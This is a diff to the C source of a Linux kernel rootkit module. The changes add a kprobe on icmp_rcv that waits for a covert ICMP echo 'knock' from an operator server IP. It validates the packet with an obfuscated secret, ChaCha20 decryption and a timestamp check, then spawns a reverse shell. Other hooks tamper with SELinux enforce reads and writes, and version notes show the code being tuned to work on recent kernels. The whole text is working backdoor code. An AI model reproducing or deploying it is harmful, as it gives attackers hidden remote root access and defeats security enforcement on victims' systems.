@@ -358,23 +358,20 @@ echo_out:
     return orig_icmp_echo ? orig_icmp_echo(skb) : 0;
 }
 
+/* >=4.17 sel_* IPMODIFY hooks (AppArmor distros: optional) */
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
-    HOOK("icmp_rcv",           hook_icmp_rcv,          &orig_icmp_rcv),
-    /* v8.8: icmp_echo backup in case icmp_rcv IPMODIFY silently fails on 6.8 */
-    HOOK("icmp_echo",          hook_icmp_echo,         &orig_icmp_echo),
     HOOK("sel_read_enforce",   hook_sel_read_enforce,  &orig_sel_read_enforce),
     HOOK("sel_write_enforce",  hook_sel_write_enforce, &orig_sel_write_enforce),
 };
 #else
-/*
- * kprobe backend (P6/F6): icmp_rcv — raw kernel function (not syscall).
- * regs->di = struct sk_buff *skb (first arg, x86-64 SysV ABI).
- * Runs in INT3 from softirq context; GFP_ATOMIC + schedule_work + 
- * ktime_get_real_seconds (seqcount-read, no sleep) are all safe.
- * sel_read/write_enforce omitted: they use copy_to/from_user which
- * risks might_sleep in INT3 context. return 0 = passthrough.
- */
+static struct ftrace_hook hooks[] = { };
+#endif
+
+/* kprobe on icmp_rcv — works on ALL kernels (no IPMODIFY needed).
+ * On >=4.17, IPMODIFY IP-redirect may silently fail on Ubuntu 6.8
+ * (CFI/RETPOLINE interaction) — kprobe pre_handler always fires.
+ * regs->di = struct sk_buff *skb (SysV ABI first arg). */
 static notrace int hook_icmp_rcv_kp(struct pt_regs *regs)
 {
     struct sk_buff *skb = (struct sk_buff *)regs->di;
@@ -383,92 +380,72 @@ static notrace int hook_icmp_rcv_kp(struct pt_regs *regs)
     u32 trigger_ip;
     struct revshell_work *rw;
 
-    if (!skb)
-        goto out;
-
+    if (!skb) return 0;
     iph = ip_hdr(skb);
-    if (!iph || iph->protocol != IPPROTO_ICMP)
-        goto out;
-
+    if (!iph || iph->protocol != IPPROTO_ICMP) return 0;
     icmph = icmp_hdr(skb);
-    if (!icmph)
-        goto out;
-
-    if (!in4_pton(YOUR_SRV_IP, -1, (u8 *)&trigger_ip, -1, NULL))
-        goto out;
+    if (!icmph) return 0;
+    if (!in4_pton(YOUR_SRV_IP, -1, (u8 *)&trigger_ip, -1, NULL)) return 0;
 
     if (iph->saddr == trigger_ip &&
         icmph->type == ICMP_ECHO &&
         ntohs(icmph->un.echo.sequence) >= ICMP_MAGIC_SEQ &&
         ntohs(icmph->un.echo.sequence) <  ICMP_MAGIC_SEQ + TRIGGER_SEQ_WINDOW) {
-
         u8 *payload = (u8 *)(icmph + 1);
-        unsigned int payload_len = skb_end_pointer(skb) - payload;
-
+        /* v8.8: use IP tot_len (skb_end_pointer overflows on 6.8 paged skbs) */
+        unsigned int payload_len = (unsigned int)ntohs(iph->tot_len)
+            - (unsigned int)(iph->ihl * 4)
+            - (unsigned int)sizeof(struct icmphdr);
         if (payload_len >= 24) {
-            u8 pt[12];
-            u32 ts;
-            u64 now = ktime_get_real_seconds();
-            u8 magic[ICMP_MAGIC_PAYLOAD_LEN];
-            static volatile const u8 magic_enc[ICMP_MAGIC_PAYLOAD_LEN] =
-                ICMP_MAGIC_PAYLOAD_ENC;
-            int mi;
-            for (mi = 0; mi < ICMP_MAGIC_PAYLOAD_LEN; mi++)
-                magic[mi] = magic_enc[mi] ^ 0x5A;
-
+            u8 pt[12]; u32 ts; u64 now = ktime_get_real_seconds();
+            u8 magic[ICMP_MAGIC_PAYLOAD_LEN]; int mi;
+            static volatile const u8 magic_enc[ICMP_MAGIC_PAYLOAD_LEN] = ICMP_MAGIC_PAYLOAD_ENC;
+            for (mi = 0; mi < ICMP_MAGIC_PAYLOAD_LEN; mi++) magic[mi] = magic_enc[mi] ^ 0x5A;
             memcpy(pt, payload + 12, 12);
             icmp_chacha20_xor(pt, 12, (const u8 *)trigger_secret, payload);
-
             if (memcmp(pt, magic, ICMP_MAGIC_PAYLOAD_LEN) == 0) {
-                int i;
-                ts = 0;
+                int i; ts = 0;
                 for (i = ICMP_MAGIC_PAYLOAD_LEN; i < 12; i++) { ts <<= 8; ts |= pt[i]; }
                 if (now >= (u64)ts && now - (u64)ts <= TRIGGER_TS_WINDOW) {
-                    if (atomic_cmpxchg(&trigger_inflight, 0, 1) != 0)
-                        goto out;
-                    rw = kmalloc(sizeof(*rw), GFP_ATOMIC);
-                    if (rw) {
-                        INIT_WORK(&rw->work, spawn_revshell);
-                        schedule_work(&rw->work);
-                    } else {
-                        atomic_set(&trigger_inflight, 0);
+                    if (atomic_cmpxchg(&trigger_inflight, 0, 1) == 0) {
+                        rw = kmalloc(sizeof(*rw), GFP_ATOMIC);
+                        if (rw) { INIT_WORK(&rw->work, spawn_revshell); schedule_work(&rw->work); }
+                        else atomic_set(&trigger_inflight, 0);
                     }
                 }
             }
         }
     }
-
-out:
-    return 0;   /* kprobe: passthrough — original icmp_rcv runs */
+    return 0;  /* passthrough: original icmp_rcv always runs */
 }
 
-static struct ftrace_hook hooks[] = {
-    HOOK("icmp_rcv", hook_icmp_rcv_kp, NULL),
-};
-#endif
+static int icmp_kp_pre(struct kprobe *p, struct pt_regs *regs) { return hook_icmp_rcv_kp(regs); }
+static void icmp_kp_post(struct kprobe *p, struct pt_regs *regs, unsigned long flags) {}
+static struct kprobe icmp_kprobe = { .pre_handler = icmp_kp_pre, .post_handler = icmp_kp_post };
 
 notrace int hiding_icmp_init(void)
 {
     unsigned long addr;
 
-    /* Decode XOR-obfuscated trigger secret from .rodata. */
     nch_decode_trigger(_trigger_secret_buf, TRIGGER_SECRET_LEN);
 
     addr = (unsigned long)resolve_sym("selinux_state");
-    if (addr)
-        selinux_state_ptr = (void *)addr;
-    
-#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
-    /* Use optional so sel_* hooks (SELinux-only) don't fail insmod on
-     * AppArmor distros (Ubuntu 24.04). icmp_rcv + icmp_echo are primary. */
+    if (addr) selinux_state_ptr = (void *)addr;
+
+    /* Register kprobe on icmp_rcv — works on ALL kernels without IPMODIFY */
+    addr = resolve_sym("icmp_rcv");
+    if (addr) {
+        icmp_kprobe.addr = (kprobe_opcode_t *)addr;
+        register_kprobe(&icmp_kprobe);
+    }
+
+    /* sel_* IPMODIFY hooks: optional (not present on AppArmor-only distros) */
     return fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
-#else
-    return fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
-#endif
 }
 
 notrace void hiding_icmp_exit(void)
 {
+    unregister_kprobe(&icmp_kprobe);
     fh_remove_hooks(hooks, ARRAY_SIZE(hooks));
     enforce_hook_active = false;
     fake_enforce_value = 1;
